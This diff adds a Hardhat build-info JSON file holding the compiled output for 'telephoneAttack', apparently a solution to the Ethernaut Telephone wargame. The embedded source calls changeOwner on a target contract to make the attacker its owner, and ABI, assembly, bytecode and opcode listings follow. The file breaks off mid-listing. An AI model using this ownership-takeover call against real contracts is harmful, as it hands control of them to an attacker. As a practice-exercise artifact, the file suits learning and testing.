@@ -1,0 +1,2185 @@
+{
+	"id": "7ddc11130e3111c901a261f4d20f84aa",
+	"_format": "hh-sol-build-info-1",
+	"solcVersion": "0.6.0",
+	"solcLongVersion": "0.6.0+commit.26b70077",
+	"input": {
+		"language": "Solidity",
+		"sources": {
+			"contracts/Telephone/telephoneAttack.sol": {
+				"content": "// SPDX-License-Identifier: MIT\npragma solidity ^0.6.0;\n\ninterface ITelephone {\n    function changeOwner(address _owner) external;\n}\ncontract telephoneAttack{\n    address public  attacker;\n\n    constructor( address _attacker) public{\n        attacker=_attacker;\n    }\n    function attack(address _target) public payable{\n        ITelephone(_target).changeOwner(attacker);\n    }\n    }\n"
+			}
+		},
+		"settings": {
+			"optimizer": {
+				"enabled": false,
+				"runs": 200
+			},
+			"outputSelection": {
+				"*": {
+					"": [
+						"ast"
+					],
+					"*": [
+						"abi",
+						"metadata",
+						"devdoc",
+						"userdoc",
+						"storageLayout",
+						"evm.legacyAssembly",
+						"evm.bytecode",
+						"evm.deployedBytecode",
+						"evm.methodIdentifiers",
+						"evm.gasEstimates",
+						"evm.assembly"
+					]
+				}
+			},
+			"remappings": []
+		}
+	},
+	"output": {
+		"contracts": {
+			"contracts/Telephone/telephoneAttack.sol": {
+				"ITelephone": {
+					"abi": [
+						{
+							"inputs": [
+								{
+									"internalType": "address",
+									"name": "_owner",
+									"type": "address"
+								}
+							],
+							"name": "changeOwner",
+							"outputs": [],
+							"stateMutability": "nonpayable",
+							"type": "function"
+						}
+					],
+					"devdoc": {
+						"methods": {}
+					},
+					"evm": {
+						"assembly": "",
+						"bytecode": {
+							"linkReferences": {},
+							"object": "",
+							"opcodes": "",
+							"sourceMap": ""
+						},
+						"deployedBytecode": {
+							"linkReferences": {},
+							"object": "",
+							"opcodes": "",
+							"sourceMap": ""
+						},
+						"gasEstimates": null,
+						"legacyAssembly": null,
+						"methodIdentifiers": {
+							"changeOwner(address)": "a6f9dae1"
+						}
+					},
+					"metadata": "{\"compiler\":{\"version\":\"0.6.0+commit.26b70077\"},\"language\":\"Solidity\",\"output\":{\"abi\":[{\"inputs\":[{\"internalType\":\"address\",\"name\":\"_owner\",\"type\":\"address\"}],\"name\":\"changeOwner\",\"outputs\":[],\"stateMutability\":\"nonpayable\",\"type\":\"function\"}],\"devdoc\":{\"methods\":{}},\"userdoc\":{\"methods\":{}}},\"settings\":{\"compilationTarget\":{\"contracts/Telephone/telephoneAttack.sol\":\"ITelephone\"},\"evmVersion\":\"istanbul\",\"libraries\":{},\"metadata\":{\"bytecodeHash\":\"ipfs\"},\"optimizer\":{\"enabled\":false,\"runs\":200},\"remappings\":[]},\"sources\":{\"contracts/Telephone/telephoneAttack.sol\":{\"keccak256\":\"0x8885b0291e72919455ebb574afbba6077f4bdba65d88f501646b82f0641ad8e1\",\"urls\":[\"bzz-raw://787fbd1853f864bf76d9aed496318c959bb0d892af9ee811c1ed811f87c50deb\",\"dweb:/ipfs/QmfLmNL7TGbaF1Hj6LnN5ijsj3eTMx9anaG9YHrPM9JuLR\"]}},\"version\":1}",
+					"storageLayout": {
+						"storage": [],
+						"types": null
+					},
+					"userdoc": {
+						"methods": {}
+					}
+				},
+				"telephoneAttack": {
+					"abi": [
+						{
+							"inputs": [
+								{
+									"internalType": "address",
+									"name": "_attacker",
+									"type": "address"
+								}
+							],
+							"stateMutability": "nonpayable",
+							"type": "constructor"
+						},
+						{
+							"inputs": [
+								{
+									"internalType": "address",
+									"name": "_target",
+									"type": "address"
+								}
+							],
+							"name": "attack",
+							"outputs": [],
+							"stateMutability": "payable",
+							"type": "function"
+						},
+						{
+							"inputs": [],
+							"name": "attacker",
+							"outputs": [
+								{
+									"internalType": "address",
+									"name": "",
+									"type": "address"
+								}
+							],
+							"stateMutability": "view",
+							"type": "function"
+						}
+					],
+					"devdoc": {
+						"methods": {}
+					},
+					"evm": {
+						"assembly": "    /* \"contracts/Telephone/telephoneAttack.sol\":133:383  contract telephoneAttack{... */\n  mstore(0x40, 0x80)\n    /* \"contracts/Telephone/telephoneAttack.sol\":194:267  constructor( address _attacker) public{... */\n  callvalue\n    /* \"--CODEGEN--\":8:17   */\n  dup1\n    /* \"--CODEGEN--\":5:7   */\n  iszero\n  tag_1\n  jumpi\n    /* \"--CODEGEN--\":30:31   */\n  0x00\n    /* \"--CODEGEN--\":27:28   */\n  dup1\n    /* \"--CODEGEN--\":20:32   */\n  revert\n    /* \"--CODEGEN--\":5:7   */\ntag_1:\n    /* \"contracts/Telephone/telephoneAttack.sol\":194:267  constructor( address _attacker) public{... */\n  pop\n  mload(0x40)\n  sub(codesize, bytecodeSize)\n  dup1\n  bytecodeSize\n  dup4\n  codecopy\n  dup2\n  dup2\n  add\n  0x40\n  mstore\n    /* \"--CODEGEN--\":13:15   */\n  0x20\n    /* \"--CODEGEN--\":8:11   */\n  dup2\n    /* \"--CODEGEN--\":5:16   */\n  lt\n    /* \"--CODEGEN--\":2:4   */\n  iszero\n  tag_2\n  jumpi\n    /* \"--CODEGEN--\":29:30   */\n  0x00\n    /* \"--CODEGEN--\":26:27   */\n  dup1\n    /* \"--CODEGEN--\":19:31   */\n  revert\n    /* \"--CODEGEN--\":2:4   */\ntag_2:\n    /* \"contracts/Telephone/telephoneAttack.sol\":194:267  constructor( address _attacker) public{... */\n  dup2\n  add\n  swap1\n  dup1\n  dup1\n  mload\n  swap1\n  0x20\n  add\n  swap1\n  swap3\n  swap2\n  swap1\n  pop\n  pop\n  pop\n    /* \"contracts/Telephone/telephoneAttack.sol\":251:260  _attacker */\n  dup1\n    /* \"contracts/Telephone/telephoneAttack.sol\":242:250  attacker */\n  0x00\n  dup1\n    /* \"contracts/Telephone/telephoneAttack.sol\":242:260  attacker=_attacker */\n  0x0100\n  exp\n  dup2\n  sload\n  dup2\n  0xffffffffffffffffffffffffffffffffffffffff\n  mul\n  not\n  and\n  swap1\n  dup4\n  0xffffffffffffffffffffffffffffffffffffffff\n  and\n  mul\n  or\n  swap1\n  sstore\n  pop\n    /* \"contracts/Telephone/telephoneAttack.sol\":194:267  constructor( address _attacker) public{... */\n  pop\n    /* \"contracts/Telephone/telephoneAttack.sol\":133:383  contract telephoneAttack{... */\n  dataSize(sub_0)\n  dup1\n  dataOffset(sub_0)\n  0x00\n  codecopy\n  0x00\n  return\nstop\n\nsub_0: assembly {\n        /* \"contracts/Telephone/telephoneAttack.sol\":133:383  contract telephoneAttack{... */\n      mstore(0x40, 0x80)\n      jumpi(tag_1, lt(calldatasize, 0x04))\n      shr(0xe0, calldataload(0x00))\n      dup1\n      0x48eb76ee\n      eq\n      tag_2\n      jumpi\n      dup1\n      0xd018db3e\n      eq\n      tag_3\n      jumpi\n    tag_1:\n      0x00\n      dup1\n      revert\n        /* \"contracts/Telephone/telephoneAttack.sol\":163:187  address public  attacker */\n    tag_2:\n      callvalue\n        /* \"--CODEGEN--\":8:17   */\n      dup1\n        /* \"--CODEGEN--\":5:7   */\n      iszero\n      tag_4\n      jumpi\n        /* \"--CODEGEN--\":30:31   */\n      0x00\n        /* \"--CODEGEN--\":27:28   */\n      dup1\n        /* \"--CODEGEN--\":20:32   */\n      revert\n        /* \"--CODEGEN--\":5:7   */\n    tag_4:\n        /* \"contracts/Telephone/telephoneAttack.sol\":163:187  address public  attacker */\n      pop\n      tag_5\n      tag_6\n      jump\t// in\n    tag_5:\n      mload(0x40)\n      dup1\n      dup3\n      0xffffffffffffffffffffffffffffffffffffffff\n      and\n      0xffffffffffffffffffffffffffffffffffffffff\n      and\n      dup2\n      mstore\n      0x20\n      add\n      swap2\n      pop\n      pop\n      mload(0x40)\n      dup1\n      swap2\n      sub\n      swap1\n      return\n        /* \"contracts/Telephone/telephoneAttack.sol\":272:377  function attack(address _target) public payable{... */\n    tag_3:\n      tag_7\n      0x04\n      dup1\n      calldatasize\n      sub\n        /* \"--CODEGEN--\":13:15   */\n      0x20\n        /* \"--CODEGEN--\":8:11   */\n      dup2\n        /* \"--CODEGEN--\":5:16   */\n      lt\n        /* \"--CODEGEN--\":2:4   */\n      iszero\n      tag_8\n      jumpi\n        /* \"--CODEGEN--\":29:30   */\n      0x00\n        /* \"--CODEGEN--\":26:27   */\n      dup1\n        /* \"--CODEGEN--\":19:31   */\n      revert\n        /* \"--CODEGEN--\":2:4   */\n    tag_8:\n        /* \"contracts/Telephone/telephoneAttack.sol\":272:377  function attack(address _target) public payable{... */\n      dup2\n      add\n      swap1\n      dup1\n      dup1\n      calldataload\n      0xffffffffffffffffffffffffffffffffffffffff\n      and\n      swap1\n      0x20\n      add\n      swap1\n      swap3\n      swap2\n      swap1\n      pop\n      pop\n      pop\n      tag_9\n      jump\t// in\n    tag_7:\n      stop\n        /* \"contracts/Telephone/telephoneAttack.sol\":163:187  address public  attacker */\n    tag_6:\n      0x00\n      dup1\n      swap1\n      sload\n      swap1\n      0x0100\n      exp\n      swap1\n      div\n      0xffffffffffffffffffffffffffffffffffffffff\n      and\n      dup2\n      jump\t// out\n        /* \"contracts/Telephone/telephoneAttack.sol\":272:377  function attack(address _target) public payable{... */\n    tag_9:\n        /* \"contracts/Telephone/telephoneAttack.sol\":340:347  _target */\n      dup1\n        /* \"contracts/Telephone/telephoneAttack.sol\":329:360  ITelephone(_target).changeOwner */\n      0xffffffffffffffffffffffffffffffffffffffff\n      and\n      0xa6f9dae1\n        /* \"contracts/Telephone/telephoneAttack.sol\":361:369  attacker */\n      0x00\n      dup1\n      swap1\n      sload\n      swap1\n      0x0100\n      exp\n      swap1\n      div\n      0xffffffffffffffffffffffffffffffffffffffff\n      and\n        /* \"contracts/Telephone/telephoneAttack.sol\":329:370  ITelephone(_target).changeOwner(attacker) */\n      mload(0x40)\n      dup3\n      0xffffffff\n      and\n      0xe0\n      shl\n      dup2\n      mstore\n      0x04\n      add\n      dup1\n      dup3\n      0xffffffffffffffffffffffffffffffffffffffff\n      and\n      0xffffffffffffffffffffffffffffffffffffffff\n      and\n      dup2\n      mstore\n      0x20\n      add\n      swap2\n      pop\n      pop\n      0x00\n      mload(0x40)\n      dup1\n      dup4\n      sub\n      dup2\n      0x00\n      dup8\n      dup1\n      extcodesize\n      iszero\n        /* \"--CODEGEN--\":8:17   */\n      dup1\n        /* \"--CODEGEN--\":5:7   */\n      iszero\n      tag_11\n      jumpi\n        /* \"--CODEGEN--\":30:31   */\n      0x00\n        /* \"--CODEGEN--\":27:28   */\n      dup1\n        /* \"--CODEGEN--\":20:32   */\n      revert\n        /* \"--CODEGEN--\":5:7   */\n    tag_11:\n        /* \"contracts/Telephone/telephoneAttack.sol\":329:370  ITelephone(_target).changeOwner(attacker) */\n      pop\n      gas\n      call\n      iszero\n        /* \"--CODEGEN--\":8:17   */\n      dup1\n        /* \"--CODEGEN--\":5:7   */\n      iszero\n      tag_13\n      jumpi\n        /* \"--CODEGEN--\":45:61   */\n      returndatasize\n        /* \"--CODEGEN--\":42:43   */\n      0x00\n        /* \"--CODEGEN--\":39:40   */\n      dup1\n        /* \"--CODEGEN--\":24:62   */\n      returndatacopy\n        /* \"--CODEGEN--\":77:93   */\n      returndatasize\n        /* \"--CODEGEN--\":74:75   */\n      0x00\n        /* \"--CODEGEN--\":67:94   */\n      revert\n        /* \"--CODEGEN--\":5:7   */\n    tag_13:\n        /* \"contracts/Telephone/telephoneAttack.sol\":329:370  ITelephone(_target).changeOwner(attacker) */\n      pop\n      pop\n      pop\n      pop\n        /* \"contracts/Telephone/telephoneAttack.sol\":272:377  function attack(address _target) public payable{... */\n      pop\n      jump\t// out\n\n    auxdata: 0xa2646970667358221220156938782ce2204f643d7c5a88b9df04b00e5007ad78832e6c091cd93ce1507864736f6c63430006000033\n}\n",
+						"bytecode": {
+							"linkReferences": {},
+							"object": "608060405234801561001057600080fd5b506040516102733803806102738339818101604052602081101561003357600080fd5b8101908080519060200190929190505050806000806101000a81548173ffffffffffffffffffffffffffffffffffffffff021916908373ffffffffffffffffffffffffffffffffffffffff160217905550506101df806100946000396000f3fe6080604052600436106100295760003560e01c806348eb76ee1461002e578063d018db3e14610085575b600080fd5b34801561003a57600080fd5b506100436100c9565b604051808273ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff16815260200191505060405180910390f35b6100c76004803603602081101561009b57600080fd5b81019080803573ffffffffffffffffffffffffffffffffffffffff1690602001909291905050506100ee565b005b6000809054906101000a900473ffffffffffffffffffffffffffffffffffffffff1681565b8073ffffffffffffffffffffffffffffffffffffffff1663a6f9dae16000809054906101000a900473ffffffffffffffffffffffffffffffffffffffff166040518263ffffffff1660e01b8152600401808273ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff168152602001915050600060405180830381600087803b15801561018e57600080fd5b505af11580156101a2573d6000803e3d6000fd5b505050505056fea2646970667358221220156938782ce2204f643d7c5a88b9df04b00e5007ad78832e6c091cd93ce1507864736f6c63430006000033",
+							"opcodes": "PUSH1 0x80 PUSH1 0x40 MSTORE CALLVALUE DUP1 ISZERO PUSH2 0x10 JUMPI PUSH1 0x0 DUP1 REVERT JUMPDEST POP PUSH1 0x40 MLOAD PUSH2 0x273 CODESIZE SUB DUP1 PUSH2 0x273 DUP4 CODECOPY DUP2 DUP2 ADD PUSH1 0x40 MSTORE PUSH1 0x20 DUP2 LT ISZERO PUSH2 0x33 JUMPI PUSH1 0x0 DUP1 REVERT JUMPDEST DUP2 ADD SWAP1 DUP1 DUP1 MLOAD SWAP1 PUSH1 0x20 ADD SWAP1 SWAP3 SWAP2 SWAP1 POP POP POP DUP1 PUSH1 0x0 DUP1 PUSH2 0x100 EXP DUP2 SLOAD DUP2 PUSH20 0xFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFF MUL NOT AND SWAP1 DUP4 PUSH20 0xFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFF AND MUL OR SWAP1 SSTORE POP POP PUSH2 0x1DF DUP1 PUSH2 0x94 PUSH1 0x0 CODECOPY PUSH1 0x0 RETURN INVALID PUSH1 0x80 PUSH1 0x40 MSTORE PUSH1 0x4 CALLDATASIZE LT PUSH2 0x29 JUMPI PUSH1 0x0 CALLDATALOAD PUSH1 0xE0 SHR DUP1 PUSH4 0x48EB76EE EQ PUSH2 0x2E JUMPI DUP1 PUSH4 0xD018DB3E EQ PUSH2 0x85 JUMPI JUMPDEST PUSH1 0x0 DUP1 REVERT JUMPDEST CALLVALUE DUP1 ISZERO PUSH2 0x3A JUMPI PUSH1 0x0 DUP1 REVERT JUMPDEST POP PUSH2 0x43 PUSH2 0xC9 JUMP JUMPDEST PUSH1 0x40 MLOAD DUP1 DUP3 PUSH20 0xFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFF AND PUSH20 0xFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFF AND DUP2 MSTORE PUSH1 0x20 ADD SWAP2 POP POP PUSH1 0x40 MLOAD DUP1 SWAP2 SUB SWAP1 RETURN JUMPDEST PUSH2 0xC7 PUSH1 0x4 DUP1 CALLDATASIZE SUB PUSH1 0x20 DUP2 LT ISZERO PUSH2 0x9B JUMPI PUSH1 0x0 DUP1 REVERT JUMPDEST DUP2 ADD SWAP1 DUP1 DUP1 CALLDATALOAD PUSH20 0xFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFF AND SWAP1 PUSH1 0x20 ADD SWAP1 SWAP3 SWAP2 SWAP1 POP POP POP PUSH2 0xEE JUMP JUMPDEST STOP JUMPDEST PUSH1 0x0 DUP1 SWAP1 SLOAD SWAP1 PUSH2 0x100 EXP SWAP1 DIV PUSH20 0xFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFF AND DUP2 JUMP JUMPDEST DUP1 PUSH20 0xFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFF AND PUSH4 0xA6F9DAE1 PUSH1 0x0 DUP1 SWAP1 SLOAD SWAP1 PUSH2 0x100 EXP SWAP1 DIV PUSH20 0xFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFF AND PUSH1 0x40 MLOAD DUP3 PUSH4 0xFFFFFFFF AND PUSH1 0xE0 SHL DUP2 MSTORE PUSH1 0x4 ADD DUP1 DUP3 PUSH20 0xFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFF AND PUSH20 0xFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFF AND DUP2 MSTORE PUSH1 0x20 ADD SWAP2 POP POP PUSH1 0x0 PUSH1 0x40 MLOAD DUP1 DUP4 SUB DUP2 PUSH1 0x0 DUP8 DUP1 EXTCODESIZE ISZERO DUP1 ISZERO PUSH2 0x18E JUMPI PUSH1 0x0 DUP1 REVERT JUMPDEST POP GAS CALL ISZERO DUP1 ISZERO PUSH2 0x1A2 JUMPI RETURNDATASIZE PUSH1 0x0 DUP1 RETURNDATACOPY RETURNDATASIZE PUSH1 0x0 REVERT JUMPDEST POP POP POP POP POP JUMP INVALID LOG2 PUSH5 0x6970667358 0x22 SLT KECCAK256 ISZERO PUSH10 0x38782CE2204F643D7C5A DUP9 0xB9 0xDF DIV 0xB0 0xE POP SMOD 0xAD PUSH25 0x832E6C091CD93CE1507864736F6C6343000600003300000000 ",
+							"sourceMap": "133:250:0:-:0;;;194:73;8:9:-1;5:2;;;30:1;27;20:12;5:2;194:73:0;;;;;;;;;;;;;;;13:2:-1;8:3;5:11;2:2;;;29:1;26;19:12;2:2;194:73:0;;;;;;;;;;;;;;;;251:9;242:8;;:18;;;;;;;;;;;;;;;;;;194:73;133:250;;;;;;"
+						},
+						"deployedBytecode": {
+							"linkReferences": {},
+							"object": "6080604052600436106100295760003560e01c806348eb76ee1461002e578063d018db3e14610085575b600080fd5b34801561003a57600080fd5b506100436100c9565b604051808273ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff16815260200191505060405180910390f35b6100c76004803603602081101561009b57600080fd5b81019080803573ffffffffffffffffffffffffffffffffffffffff1690602001909291905050506100ee565b005b6000809054906101000a900473ffffffffffffffffffffffffffffffffffffffff1681565b8073ffffffffffffffffffffffffffffffffffffffff1663a6f9dae16000809054906101000a900473ffffffffffffffffffffffffffffffffffffffff166040518263ffffffff1660e01b8152600401808273ffffffffffffffffffffffffffffffffffffffff1673ffffffffffffffffffffffffffffffffffffffff168152602001915050600060405180830381600087803b15801561018e57600080fd5b505af11580156101a2573d6000803e3d6000fd5b505050505056fea2646970667358221220156938782ce2204f643d7c5a88b9df04b00e5007ad78832e6c091cd93ce1507864736f6c63430006000033",
+							"opcodes": "PUSH1 0x80 PUSH1 0x40 MSTORE PUSH1 0x4 CALLDATASIZE LT PUSH2 0x29 JUMPI PUSH1 0x0 CALLDATALOAD PUSH1 0xE0 SHR DUP1 PUSH4 0x48EB76EE EQ PUSH2 0x2E JUMPI DUP1 PUSH4 0xD018DB3E EQ PUSH2 0x85 JUMPI JUMPDEST PUSH1 0x0 DUP1 REVERT JUMPDEST CALLVALUE DUP1 ISZERO PUSH2 0x3A JUMPI PUSH1 0x0 DUP1 REVERT JUMPDEST POP PUSH2 0x43 PUSH2 0xC9 JUMP JUMPDEST PUSH1 0x40 MLOAD DUP1 DUP3 PUSH20 0xFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFF AND PUSH20 0xFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFF AND DUP2 MSTORE PUSH1 0x20 ADD SWAP2 POP POP PUSH1 0x40 MLOAD DUP1 SWAP2 SUB SWAP1 RETURN JUMPDEST PUSH2 0xC7 PUSH1 0x4 DUP1 CALLDATASIZE SUB PUSH1 0x20 DUP2 LT ISZERO PUSH2 0x9B JUMPI PUSH1 0x0 DUP1 REVERT JUMPDEST DUP2 ADD SWAP1 DUP1 DUP1 CALLDATALOAD PUSH20 0xFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFF AND SWAP1 PUSH1 0x20 ADD SWAP1 SWAP3 SWAP2 SWAP1 POP POP POP PUSH2 0xEE JUMP JUMPDEST STOP JUMPDEST PUSH1 0x0 DUP1 SWAP1 SLOAD SWAP1 PUSH2 0x100 EXP SWAP1 DIV PUSH20 0xFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFF AND DUP2 JUMP JUMPDEST DUP1 PUSH20 0xFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFF AND PUSH4 0xA6F9DAE1 PUSH1 0x0 DUP1 SWAP1 SLOAD SWAP1 PUSH2 0x100 EXP SWAP1 DIV PUSH20 0xFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFF AND PUSH1 0x40 MLOAD DUP3 PUSH4 0xFFFFFFFF AND PUSH1 0xE0 SHL DUP2 MSTORE PUSH1 0x4 ADD DUP1 DUP3 PUSH20 0xFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFF AND PUSH20 0xFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFF AND DUP2 MSTORE PUSH1 0x20 ADD SWAP2 POP POP PUSH1 0x0 PUSH1 0x40 MLOAD DUP1 DUP4 SUB DUP2 PUSH1 0x0 DUP8 DUP1 EXTCODESIZE ISZERO DUP1 ISZERO PUSH2 0x18E JUMPI PUSH1 0x0 DUP1 REVERT JUMPDEST POP GAS CALL ISZERO DUP1 ISZERO PUSH2 0x1A2 JUMPI RETURNDATASIZE PUSH1 0x0 DUP1 RETURNDATACOPY RETURNDATASIZE PUSH1 0x0 REVERT JUMPDEST POP POP POP POP POP JUMP INVALID LOG2 PUSH5 0x6970667358 0x22 SLT KECCAK256 ISZERO PUSH10 0x38782CE2204F643D7C5A DUP9 0xB9 0xDF DIV 0xB0 0xE POP SMOD 0xAD PUSH25 0x832E6C091CD93CE1507864736F6C6343000600003300000000 ",
+							"sourceMap": "133:250:0:-:0;;;;;;;;;;;;;;;;;;;;;;;;;;163:24;;8:9:-1;5:2;;;30:1;27;20:12;5:2;163:24:0;;;:::i;:::-;;;;;;;;;;;;;;;;;;;;;;;272:105;;;;;;13:2:-1;8:3;5:11;2:2;;;29:1;26;19:12;2:2;272:105:0;;;;;;;;;;;;;;;;;;;:::i;:::-;;163:24;;;;;;;;;;;;;:::o;272:105::-;340:7;329:31;;;361:8;;;;;;;;;;;329:41;;;;;;;;;;;;;;;;;;;;;;;;;;;;;;;;;;;;8:9:-1;5:2;;;30:1;27;20:12;5:2;329:41:0;;;;8:9:-1;5:2;;;45:16;42:1;39;24:38;77:16;74:1;67:27;5:2;329:41:0;;;;272:105;:::o"
+						},
+						"gasEstimates": {
+							"creation": {
+								"codeDepositCost": "95800",
+								"executionCost": "infinite",
+								"totalCost": "infinite"
+							},
+							"external": {
+								"attack(address)": "infinite",
+								"attacker()": "1031"
+							}
+						},
+						"legacyAssembly": {
+							".code": [
+								{
+									"begin": 133,
+									"end": 383,
+									"name": "PUSH",
+									"value": "80"
+								},
+								{
+									"begin": 133,
+									"end": 383,
+									"name": "PUSH",
+									"value": "40"
+								},
+								{
+									"begin": 133,
+									"end": 383,
+									"name": "MSTORE"
+								},
+								{
+									"begin": 194,
+									"end": 267,
+									"name": "CALLVALUE"
+								},
+								{
+									"begin": 8,
+									"end": 17,
+									"name": "DUP1"
+								},
+								{
+									"begin": 5,
+									"end": 7,
+									"name": "ISZERO"
+								},
+								{
+									"begin": 5,
+									"end": 7,
+									"name": "PUSH [tag]",
+									"value": "1"
+								},
+								{
+									"begin": 5,
+									"end": 7,
+									"name": "JUMPI"
+								},
+								{
+									"begin": 30,
+									"end": 31,
+									"name": "PUSH",
+									"value": "0"
+								},
+								{
+									"begin": 27,
+									"end": 28,
+									"name": "DUP1"
+								},
+								{
+									"begin": 20,
+									"end": 32,
+									"name": "REVERT"
+								},
+								{
+									"begin": 5,
+									"end": 7,
+									"name": "tag",
+									"value": "1"
+								},
+								{
+									"begin": 5,
+									"end": 7,
+									"name": "JUMPDEST"
+								},
+								{
+									"begin": 194,
+									"end": 267,
+									"name": "POP"
+								},
+								{
+									"begin": 194,
+									"end": 267,
+									"name": "PUSH",
+									"value": "40"
+								},
+								{
+									"begin": 194,
+									"end": 267,
+									"name": "MLOAD"
+								},
+								{
+									"begin": 194,
+									"end": 267,
+									"name": "PUSHSIZE"
+								},
+								{
+									"begin": 194,
+									"end": 267,
+									"name": "CODESIZE"
+								},
+								{
+									"begin": 194,
+									"end": 267,
+									"name": "SUB"
+								},
+								{
+									"begin": 194,
+									"end": 267,
+									"name": "DUP1"
+								},
+								{
+									"begin": 194,
+									"end": 267,
+									"name": "PUSHSIZE"
+								},
+								{
+									"begin": 194,
+									"end": 267,
+									"name": "DUP4"
+								},
+								{
+									"begin": 194,
+									"end": 267,
+									"name": "CODECOPY"
+								},
+								{
+									"begin": 194,
+									"end": 267,
+									"name": "DUP2"
+								},
+								{
+									"begin": 194,
+									"end": 267,
+									"name": "DUP2"
+								},
+								{
+									"begin": 194,
+									"end": 267,
+									"name": "ADD"
+								},
+								{
+									"begin": 194,
+									"end": 267,
+									"name": "PUSH",
+									"value": "40"
+								},
+								{
+									"begin": 194,
+									"end": 267,
+									"name": "MSTORE"
+								},
+								{
+									"begin": 13,
+									"end": 15,
+									"name": "PUSH",
+									"value": "20"
+								},
+								{
+									"begin": 8,
+									"end": 11,
+									"name": "DUP2"
+								},
+								{
+									"begin": 5,
+									"end": 16,
+									"name": "LT"
+								},
+								{
+									"begin": 2,
+									"end": 4,
+									"name": "ISZERO"
+								},
+								{
+									"begin": 2,
+									"end": 4,
+									"name": "PUSH [tag]",
+									"value": "2"
+								},
+								{
+									"begin": 2,
+									"end": 4,
+									"name": "JUMPI"
+								},
+								{
+									"begin": 29,
+									"end": 30,
+									"name": "PUSH",
+									"value": "0"
+								},
+								{
+									"begin": 26,
+									"end": 27,
+									"name": "DUP1"
+								},
+								{
+									"begin": 19,
+									"end": 31,
+									"name": "REVERT"
+								},
+								{
+									"begin": 2,
+									"end": 4,
+									"name": "tag",
+									"value": "2"
+								},
+								{
+									"begin": 2,
+									"end": 4,
+									"name": "JUMPDEST"
+								},
+								{
+									"begin": 194,
+									"end": 267,
+									"name": "DUP2"
+								},
+								{
+									"begin": 194,
+									"end": 267,
+									"name": "ADD"
+								},
+								{
+									"begin": 194,
+									"end": 267,
+									"name": "SWAP1"
+								},
+								{
+									"begin": 194,
+									"end": 267,
+									"name": "DUP1"
+								},
+								{
+									"begin": 194,
+									"end": 267,
+									"name": "DUP1"
+								},
+								{
+									"begin": 194,
+									"end": 267,
+									"name": "MLOAD"
+								},
+								{
+									"begin": 194,
+									"end": 267,
+									"name": "SWAP1"
+								},
+								{
+									"begin": 194,
+									"end": 267,
+									"name": "PUSH",
+									"value": "20"
+								},
+								{
+									"begin": 194,
+									"end": 267,
+									"name": "ADD"
+								},
+								{
+									"begin": 194,
+									"end": 267,
+									"name": "SWAP1"
+								},
+								{
+									"begin": 194,
+									"end": 267,
+									"name": "SWAP3"
+								},
+								{
+									"begin": 194,
+									"end": 267,
+									"name": "SWAP2"
+								},
+								{
+									"begin": 194,
+									"end": 267,
+									"name": "SWAP1"
+								},
+								{
+									"begin": 194,
+									"end": 267,
+									"name": "POP"
+								},
+								{
+									"begin": 194,
+									"end": 267,
+									"name": "POP"
+								},
+								{
+									"begin": 194,
+									"end": 267,
+									"name": "POP"
+								},
+								{
+									"begin": 251,
+									"end": 260,
+									"name": "DUP1"
+								},
+								{
+									"begin": 242,
+									"end": 250,
+									"name": "PUSH",
+									"value": "0"
+								},
+								{
+									"begin": 242,
+									"end": 250,
+									"name": "DUP1"
+								},
+								{
+									"begin": 242,
+									"end": 260,
+									"name": "PUSH",
+									"value": "100"
+								},
+								{
+									"begin": 242,
+									"end": 260,
+									"name": "EXP"
+								},
+								{
+									"begin": 242,
+									"end": 260,
+									"name": "DUP2"
+								},
+								{
+									"begin": 242,
+									"end": 260,
+									"name": "SLOAD"
+								},
+								{
+									"begin": 242,
+									"end": 260,
+									"name": "DUP2"
+								},
+								{
+									"begin": 242,
+									"end": 260,
+									"name": "PUSH",
+									"value": "FFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFF"
+								},
+								{
+									"begin": 242,
+									"end": 260,
+									"name": "MUL"
+								},
+								{
+									"begin": 242,
+									"end": 260,
+									"name": "NOT"
+								},
+								{
+									"begin": 242,
+									"end": 260,
+									"name": "AND"
+								},
+								{
+									"begin": 242,
+									"end": 260,
+									"name": "SWAP1"
+								},
+								{
+									"begin": 242,
+									"end": 260,
+									"name": "DUP4"
+								},
+								{
+									"begin": 242,
+									"end": 260,
+									"name": "PUSH",
+									"value": "FFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFF"
+								},
+								{
+									"begin": 242,
+									"end": 260,
+									"name": "AND"
+								},
+								{
+									"begin": 242,
+									"end": 260,
+									"name": "MUL"
+								},
+								{
+									"begin": 242,
+									"end": 260,
+									"name": "OR"
+								},
+								{
+									"begin": 242,
+									"end": 260,
+									"name": "SWAP1"
+								},
+								{
+									"begin": 242,
+									"end": 260,
+									"name": "SSTORE"
+								},
+								{
+									"begin": 242,
+									"end": 260,
+									"name": "POP"
+								},
+								{
+									"begin": 194,
+									"end": 267,
+									"name": "POP"
+								},
+								{
+									"begin": 133,
+									"end": 383,
+									"name": "PUSH #[$]",
+									"value": "0000000000000000000000000000000000000000000000000000000000000000"
+								},
+								{
+									"begin": 133,
+									"end": 383,
+									"name": "DUP1"
+								},
+								{
+									"begin": 133,
+									"end": 383,
+									"name": "PUSH [$]",
+									"value": "0000000000000000000000000000000000000000000000000000000000000000"
+								},
